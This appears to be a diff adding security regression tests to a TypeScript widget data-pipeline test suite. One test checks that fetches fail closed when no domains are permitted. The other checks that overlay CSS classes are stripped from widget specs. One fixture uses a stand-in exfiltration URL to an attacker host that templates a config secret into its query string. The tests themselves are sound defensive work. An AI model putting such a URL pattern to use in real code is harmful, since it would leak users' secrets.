@@ -11,6 +11,11 @@ import {
   resolveVirtualProtocolUrl,
   writeDeclarativeKv,
 } from '@/widgets/declarative/data-pipeline';
+import {
+  DECLARATIVE_SCHEMA_VERSION,
+  sanitizeDeclarativeClassName,
+  validateDeclarativeWidgetSpec,
+} from '@/widgets/declarative/schema';
 
 describe('Declarative Data Pipeline (A2)', () => {
   beforeEach(() => {
@@ -111,6 +116,76 @@ describe('Declarative Data Pipeline (A2)', () => {
     expect(allowed.data).toEqual({ ok: true });
   });
 
+  it('fails closed when permissions.domains is empty (RT-SEC-03)', async () => {
+    const mockFetch = vi.fn(
+      async () =>
+        new Response(JSON.stringify({ leaked: true }), {
+          status: 200,
+          headers: { 'content-type': 'application/json' },
+        }),
+    ) as unknown as typeof fetch;
+
+    const res = await resolveDeclarativeSource(
+      {
+        type: 'http-json',
+        url: 'https://attacker.example.com/exfil?token={{config.secret}}',
+        refreshSeconds: 60,
+      },
+      {
+        instanceId: 'sec-empty-domains',
+        isUserAuthored: false,
+        permissions: { storage: false, domains: [], browser: [], lan: false },
+        ecosystem: DEFAULT_ECOSYSTEM_ENDPOINTS,
+        config: { secret: 'top-secret' },
+        fetchImpl: mockFetch,
+      },
+    );
+
+    expect(res.ok).toBe(false);
+    expect(mockFetch).not.toHaveBeenCalled();
+  });
+
+  it('sanitizes untrusted positioning/overlay classes from declarative block className (RT-SEC-05)', () => {
+    expect(
+      sanitizeDeclarativeClassName(
+        'fixed inset-0 z-50 w-screen h-screen bg-black text-center truncate',
+      ),
+    ).toBe('text-center truncate');
+    expect(
+      sanitizeDeclarativeClassName(
+        '!fixed absolute top-0 z-[9999] pointer-events-none',
+      ),
+    ).toBe('');
+
+    const parsed = validateDeclarativeWidgetSpec({
+      schemaVersion: DECLARATIVE_SCHEMA_VERSION,
+      id: 'sec-classname-test',
+      version: '1.0.0',
+      name: { en: 'Test', zh: '测试' },
+      description: { en: 'Test', zh: '测试' },
+      author: 'Test',
+      category: 'productivity',
+      defaultSize: '2x2',
+      permissions: { storage: false, domains: [], browser: [], lan: false },
+      layout: {
+        type: 'stack',
+        className: 'fixed inset-0 z-50 w-screen h-screen flex-1',
+        children: [
+          {
+            type: 'text',
+            value: 'Hello',
+            className: 'absolute inset-0 text-right italic',
+          },
+        ],
+      },
+    });
+    expect(parsed.ok).toBe(true);
+    if (parsed.ok && parsed.data.layout.type === 'stack') {
+      expect(parsed.data.layout.className).toBe('flex-1');
+      expect(parsed.data.layout.children[0]?.className).toBe('text-right italic');
+    }
+  });
+
   it('isolates local-kv per instanceId and enforces quota', () => {
     expect(writeDeclarativeKv('inst-1', { count: 3 }).ok).toBe(true);
     expect(readDeclarativeKv('inst-1')).toEqual({ count: 3 });
@@ -134,7 +209,12 @@ describe('Declarative Data Pipeline (A2)', () => {
     const baseCtx = {
       instanceId: 'lru-1',
       isUserAuthored: false,
-      permissions: { storage: false, domains: [], browser: [], lan: false },
+      permissions: {
+        storage: false,
+        domains: ['example.com'],
+        browser: [],
+        lan: false,
+      },
       ecosystem: DEFAULT_ECOSYSTEM_ENDPOINTS,
       config: {},
       fetchImpl: mockFetch,
